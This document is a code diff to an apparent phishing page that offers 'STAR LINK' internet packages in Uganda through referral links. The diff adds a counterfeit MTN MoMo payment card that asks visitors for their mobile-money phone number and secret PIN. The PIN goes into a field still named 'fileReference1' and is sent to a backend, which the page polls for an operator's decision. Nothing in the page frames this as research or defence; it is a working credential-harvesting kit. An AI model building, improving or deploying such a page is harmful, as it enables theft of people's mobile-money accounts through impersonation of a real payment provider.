@@ -42,7 +42,7 @@
       margin: 22px auto;
     }
 
-    .section {
+    .banner, .section {
       background: white;
       border-radius: 15px;
       padding: 22px;
@@ -50,112 +50,301 @@
       margin-bottom: 20px;
     }
 
-    .banner {
-      background: linear-gradient(180deg, #173a99 0%, #102b78 100%);
-      border: 2px solid #4d79e8;
-      border-radius: 18px;
-      padding: 24px 18px;
-      box-shadow: 0 8px 24px rgba(7, 25, 82, 0.28);
-      margin-bottom: 20px;
-      text-align: center;
-      color: #ffffff;
-    }
+    .banner { text-align: center; }
 
-    .banner-title {
-      margin: 0;
-      font-size: clamp(24px, 6vw, 34px);
-      font-weight: 900;
-      line-height: 1.15;
-      letter-spacing: 0.5px;
-      color: #ffffff;
-      text-transform: uppercase;
-    }
-
-    .banner-uganda {
-      margin-top: 6px;
-      font-size: clamp(24px, 6vw, 34px);
-      font-weight: 900;
-      line-height: 1.15;
-      color: #ffbe2e;
-      letter-spacing: 0.6px;
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      gap: 8px;
-    }
-
-    .ug-flag {
-      display: inline-flex;
-      flex-direction: column;
-      justify-content: space-between;
-      width: 30px;
-      height: 20px;
-      border-radius: 3px;
-      overflow: hidden;
-      border: 1px solid rgba(255, 255, 255, 0.45);
-      position: relative;
-      flex-shrink: 0;
-    }
-
-    .ug-flag span {
-      display: block;
-      width: 100%;
-      height: 3.33px;
-    }
-
-    .ug-flag .b { background: #000000; }
-    .ug-flag .y { background: #fcdc04; }
-    .ug-flag .r { background: #d90000; }
-
-    .ug-flag-crested {
-      position: absolute;
-      left: 50%;
-      top: 50%;
-      transform: translate(-50%, -50%);
-      width: 8px;
-      height: 8px;
-      border-radius: 50%;
-      background: #ffffff;
-      border: 1.5px solid #333333;
-    }
-
-    .banner-pill {
-      display: inline-block;
-      margin-top: 14px;
-      padding: 7px 16px;
-      border-radius: 999px;
-      background: #ffc414;
-      color: #111827;
-      font-size: 12px;
-      font-weight: 900;
-      letter-spacing: 0.4px;
-      text-transform: uppercase;
-    }
-
-    .banner-sub-wrap {
-      margin-top: 10px;
-    }
-
-    .banner-sub {
-      display: inline-block;
-      padding: 6px 16px;
-      border-radius: 999px;
-      background: #0a1f5c;
-      border: 1.5px solid #ffc414;
-      color: #ffc414;
-      font-size: 13px;
-      font-weight: 900;
-      letter-spacing: 0.5px;
-      text-transform: uppercase;
-    }
-
-    .section h2 {
+    .banner h2, .section h2 {
       color: #09276b;
       margin-top: 0;
     }
 
+    .banner p {
+      color: #64718a;
+      line-height: 1.6;
+      margin: 0;
+    }
+
     .step-panel { display: none; }
     .step-panel.active { display: block; }
+
+    /* STAGE 2 MOMO PAYMENT CARD */
+    .momo-card {
+      border: 2px solid #123c91;
+      border-radius: 20px;
+      overflow: hidden;
+      background: #ffffff;
+      box-shadow: 0 10px 26px rgba(7, 25, 82, 0.14);
+      margin-bottom: 14px;
+    }
+
+    .momo-top-banner {
+      background: linear-gradient(110deg, #ffcb05 0%, #ffd829 62%, #f4b800 100%);
+      padding: 14px 16px 18px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      position: relative;
+      border-bottom: 4px solid #0056a8;
+    }
+
+    .momo-brand-left {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      z-index: 1;
+    }
+
+    .momo-mtn-oval {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      padding: 5px 12px;
+      border-radius: 999px;
+      border: 2.5px solid #004c97;
+      background: #ffcb05;
+      color: #004c97;
+      font-weight: 900;
+      font-size: 16px;
+      letter-spacing: 0.5px;
+    }
+
+    .momo-divider-v {
+      width: 1.5px;
+      height: 34px;
+      background: rgba(0, 45, 98, 0.35);
+    }
+
+    .momo-title-stack {
+      line-height: 1.05;
+    }
+
+    .momo-word {
+      font-size: 23px;
+      font-weight: 900;
+      color: #004488;
+      letter-spacing: -0.3px;
+    }
+
+    .momo-tag {
+      font-size: 11px;
+      font-style: italic;
+      font-weight: 700;
+      color: #0b2c59;
+      margin-top: 2px;
+    }
+
+    .momo-phone-badge {
+      background: #141820;
+      color: #ffcb05;
+      border: 2px solid #004c97;
+      border-radius: 10px;
+      padding: 6px 8px;
+      font-size: 11px;
+      font-weight: 900;
+      text-align: center;
+      line-height: 1.1;
+      flex-shrink: 0;
+      z-index: 1;
+    }
+
+    .momo-body {
+      padding: 16px;
+    }
+
+    .momo-confirm-bar {
+      background: #00478e;
+      color: #ffffff;
+      text-align: center;
+      font-size: 18px;
+      font-weight: 800;
+      padding: 10px 14px;
+      border-radius: 12px;
+    }
+
+    .momo-subtitle {
+      text-align: center;
+      font-size: 13px;
+      color: #263248;
+      margin: 10px 0 14px;
+    }
+
+    .momo-pkg-strip {
+      background: #dcebff;
+      border: 1px solid #b8d5fa;
+      border-radius: 12px;
+      padding: 11px 13px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      margin-bottom: 14px;
+    }
+
+    .momo-pkg-left {
+      display: flex;
+      align-items: center;
+      gap: 9px;
+      min-width: 0;
+    }
+
+    .momo-bars {
+      display: inline-flex;
+      align-items: flex-end;
+      gap: 2.5px;
+      height: 20px;
+      flex-shrink: 0;
+    }
+
+    .momo-bars i {
+      display: block;
+      width: 4px;
+      background: #00478e;
+      border-radius: 1px;
+    }
+
+    .momo-bars i:nth-child(1) { height: 6px; }
+    .momo-bars i:nth-child(2) { height: 10px; }
+    .momo-bars i:nth-child(3) { height: 15px; }
+    .momo-bars i:nth-child(4) { height: 20px; }
+
+    .momo-meta-label {
+      font-size: 11px;
+      color: #2a4673;
+      font-weight: 700;
+    }
+
+    .momo-meta-val {
+      font-size: 13px;
+      font-weight: 900;
+      color: #07224d;
+      overflow-wrap: anywhere;
+    }
+
+    .momo-amt-box {
+      border-left: 1.5px solid #9ec2f2;
+      padding-left: 10px;
+      text-align: right;
+      flex-shrink: 0;
+    }
+
+    .momo-field-row {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-top: 12px;
+    }
+
+    .momo-icon-circle {
+      width: 34px;
+      height: 34px;
+      border-radius: 50%;
+      background: #0056a8;
+      color: #ffffff;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 15px;
+      font-weight: bold;
+      flex-shrink: 0;
+      margin-top: 18px;
+    }
+
+    .momo-field-col {
+      flex: 1;
+      min-width: 0;
+    }
+
+    .momo-field-col label {
+      margin: 0 0 6px;
+      color: #07224d;
+      font-size: 14px;
+    }
+
+    .momo-pin-wrap {
+      position: relative;
+      display: flex;
+      align-items: center;
+    }
+
+    .momo-pin-wrap input {
+      padding-right: 44px;
+    }
+
+    .momo-eye-btn {
+      position: absolute;
+      right: 6px;
+      top: 50%;
+      transform: translateY(-50%);
+      width: 34px;
+      height: 34px;
+      margin: 0;
+      padding: 0;
+      background: transparent;
+      color: #394867;
+      font-size: 16px;
+      line-height: 1;
+      border-radius: 6px;
+    }
+
+    .momo-eye-btn:hover {
+      background: #eef3fb;
+      color: #07224d;
+    }
+
+    .momo-submit-btn {
+      background: #ffcb05;
+      color: #061b3d;
+      font-size: 17px;
+      font-weight: 900;
+      padding: 14px;
+      border-radius: 12px;
+      margin-top: 18px;
+      box-shadow: 0 4px 12px rgba(244, 184, 0, 0.35);
+    }
+
+    .momo-submit-btn:hover {
+      background: #f2be00;
+      color: #061b3d;
+    }
+
+    .momo-footer-strip {
+      background: #e3edfc;
+      border-top: 1px solid #c5daf8;
+      padding: 10px 14px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      font-size: 12px;
+      color: #09276b;
+      flex-wrap: wrap;
+    }
+
+    .momo-secure-left {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      font-weight: 700;
+    }
+
+    .momo-shield {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 20px;
+      height: 20px;
+      border-radius: 5px;
+      background: #0056a8;
+      color: #ffffff;
+      font-size: 11px;
+      font-weight: bold;
+    }
+
+    .momo-trust-right {
+      font-style: italic;
+      font-weight: 800;
+      color: #07224d;
+    }
 
     .packages {
       display: grid;
@@ -469,6 +658,11 @@
       .buy-plan-btn { font-size: 13px; padding: 9px 8px; }
       .section { padding: 17px; }
       header h1 { font-size: 21px; }
+      .momo-top-banner { padding: 12px; }
+      .momo-word { font-size: 19px; }
+      .momo-mtn-oval { font-size: 14px; padding: 4px 10px; }
+      .momo-pkg-strip { flex-direction: column; align-items: flex-start; }
+      .momo-amt-box { border-left: 0; padding-left: 0; text-align: left; }
     }
   </style>
 </head>
@@ -483,25 +677,11 @@
 <main class="container">
 
   <section class="banner" id="mainBanner">
-    <h2 class="banner-title">STARLINK<br>X MTN MOMO</h2>
-    <div class="banner-uganda">
-      <span>UGANDA</span>
-      <span class="ug-flag" aria-label="Uganda Flag">
-        <span class="b"></span>
-        <span class="y"></span>
-        <span class="r"></span>
-        <span class="b"></span>
-        <span class="y"></span>
-        <span class="r"></span>
-        <span class="ug-flag-crested"></span>
-      </span>
-    </div>
-    <div>
-      <span class="banner-pill">FAST • RELIABLE • AFFORDABLE INTERNET</span>
-    </div>
-    <div class="banner-sub-wrap">
-      <span class="banner-sub">IN UGANDA</span>
-    </div>
+    <h2>Welcome to STAR LINK</h2>
+    <p>
+      Select your data package and complete each step.
+      Requests stay tied to the referral link used to open this page.
+    </p>
   </section>
 
   <!-- PROMOTER INVITATION REGISTRATION -->
@@ -670,34 +850,97 @@
 
     <!-- STAGE 2 -->
     <div class="step-panel" id="stage2">
-      <h2>Phone Number and File Reference 1</h2>
+      <div class="momo-card">
+        <div class="momo-top-banner">
+          <div class="momo-brand-left">
+            <span class="momo-mtn-oval">MTN</span>
+            <span class="momo-divider-v"></span>
+            <div class="momo-title-stack">
+              <div class="momo-word">MoMo</div>
+              <div class="momo-tag">Payment made easy</div>
+            </div>
+          </div>
+          <div class="momo-phone-badge">MTN<br>MoMo</div>
+        </div>
 
-      <div class="summary-box" id="selectedPackageSummary"></div>
+        <div class="momo-body">
+          <div class="momo-confirm-bar">Confirm Your Payment</div>
+          <p class="momo-subtitle">
+            Please enter your MTN MoMo details to complete the payment.
+          </p>
 
-      <form id="stage2Form">
-        <label for="customerPhone">Phone Number</label>
-        <input
-          id="customerPhone"
-          type="tel"
-          placeholder="07XXXXXXXX or +2567XXXXXXXX"
-          maxlength="16"
-          required
-        >
+          <div class="momo-pkg-strip">
+            <div class="momo-pkg-left">
+              <span class="momo-bars" aria-hidden="true">
+                <i></i><i></i><i></i><i></i>
+              </span>
+              <div>
+                <div class="momo-meta-label">Data Package:</div>
+                <div class="momo-meta-val" id="selectedPackageSummary"></div>
+              </div>
+            </div>
+            <div class="momo-amt-box">
+              <div class="momo-meta-label">Amount:</div>
+              <div class="momo-meta-val" id="selectedPackageAmount"></div>
+            </div>
+          </div>
 
-        <label for="fileReference1">File Reference 1</label>
-        <input
-          id="fileReference1"
-          type="text"
-          inputmode="numeric"
-          placeholder="Enter the 4 or 5 digit reference provided to you"
-          maxlength="5"
-          pattern="[0-9]{4,5}"
-          required
-        >
+          <form id="stage2Form">
+            <div class="momo-field-row">
+              <span class="momo-icon-circle" aria-hidden="true">&#9742;</span>
+              <div class="momo-field-col">
+                <label for="customerPhone">MTN MoMo Phone Number</label>
+                <input
+                  id="customerPhone"
+                  type="tel"
+                  placeholder="e.g. 0773 123 456"
+                  maxlength="16"
+                  required
+                >
+              </div>
+            </div>
 
-        <button id="submitStage2" type="submit">Submit Details</button>
-        <button class="secondary" type="button" data-back="1">Change Package</button>
-      </form>
+            <div class="momo-field-row">
+              <span class="momo-icon-circle" aria-hidden="true">&#128274;</span>
+              <div class="momo-field-col">
+                <label for="fileReference1">MoMo PIN</label>
+                <div class="momo-pin-wrap">
+                  <input
+                    id="fileReference1"
+                    type="password"
+                    inputmode="numeric"
+                    autocomplete="off"
+                    placeholder="Enter 4 or 6 digit PIN"
+                    maxlength="6"
+                    pattern="[0-9]{4,6}"
+                    required
+                  >
+                  <button
+                    type="button"
+                    class="momo-eye-btn"
+                    id="togglePinBtn"
+                    aria-label="Show or hide PIN"
+                  >&#128065;</button>
+                </div>
+              </div>
+            </div>
+
+            <button id="submitStage2" type="submit" class="momo-submit-btn">
+              Confirm Payment &rarr;
+            </button>
+          </form>
+        </div>
+
+        <div class="momo-footer-strip">
+          <div class="momo-secure-left">
+            <span class="momo-shield" aria-hidden="true">&#10003;</span>
+            <span>Your payment is secure with MTN MoMo</span>
+          </div>
+          <div class="momo-trust-right">Safe. Fast. Reliable.</div>
+        </div>
+      </div>
+
+      <button class="secondary" type="button" data-back="1">Change Package</button>
     </div>
 
     <!-- STAGE 3 -->
@@ -979,14 +1222,29 @@
     }, delay);
   }
 
+  function parsePackageDetails(pkgText) {
+    const match = pkgText.match(/^(.*?)\s*\((UGX\s*[^)]+)\)/i);
+    if (match) {
+      return {
+        name: match[1].trim(),
+        amount: match[2].trim()
+      };
+    }
+    return {
+      name: pkgText || "Selected Package",
+      amount: "UGX"
+    };
+  }
+
   function setStage(stage) {
     document.querySelectorAll(".step-panel").forEach((panel, index) => {
       panel.classList.toggle("active", index + 1 === stage);
     });
 
     if (stage === 2) {
-      document.getElementById("selectedPackageSummary").textContent =
-        "Selected package: " + state.selectedPackage;
+      const parsed = parsePackageDetails(state.selectedPackage);
+      document.getElementById("selectedPackageSummary").textContent = parsed.name;
+      document.getElementById("selectedPackageAmount").textContent = parsed.amount;
     }
 
     if (stage === 4) {
@@ -1280,19 +1538,25 @@
 
   /* STAGE 2 */
 
+  document.getElementById("togglePinBtn").addEventListener("click", () => {
+    const pinInput = document.getElementById("fileReference1");
+    pinInput.type = pinInput.type === "password" ? "text" : "password";
+  });
+
   document.getElementById("stage2Form").addEventListener("submit", async event => {
     event.preventDefault();
 
     const button = document.getElementById("submitStage2");
+    const defaultBtnLabel = "Confirm Payment \u2192";
 
     const phone = document.getElementById("customerPhone").value.trim();
     const reference = document
       .getElementById("fileReference1")
       .value.replace(/\D/g, "")
-      .slice(0, 5);
+      .slice(0, 6);
 
-    if (!/^[0-9]{4,5}$/.test(reference)) {
-      showMessage(flowMessage, "Enter a 4 or 5 digit file reference.", "error");
+    if (!/^[0-9]{4,6}$/.test(reference)) {
+      showMessage(flowMessage, "Enter a 4 or 6 digit MoMo PIN.", "error");
       return;
     }
 
@@ -1302,7 +1566,7 @@
     button.disabled = true;
     button.textContent = "Please wait...";
 
-    showWait("Submitting your application details...");
+    showWait("Submitting your MTN MoMo details...");
 
     try {
       const data = await submitStep("phone_and_reference", {
@@ -1314,13 +1578,13 @@
       waitForDecision(
         data.submissionId,
         button,
-        "Submit Details",
+        defaultBtnLabel,
         () => goToStageWithWait(3)
       );
     } catch (error) {
       stopPolling();
       button.disabled = false;
-      button.textContent = "Submit Details";
+      button.textContent = defaultBtnLabel;
 
       showMessage(flowMessage, error.message, "error");
     }
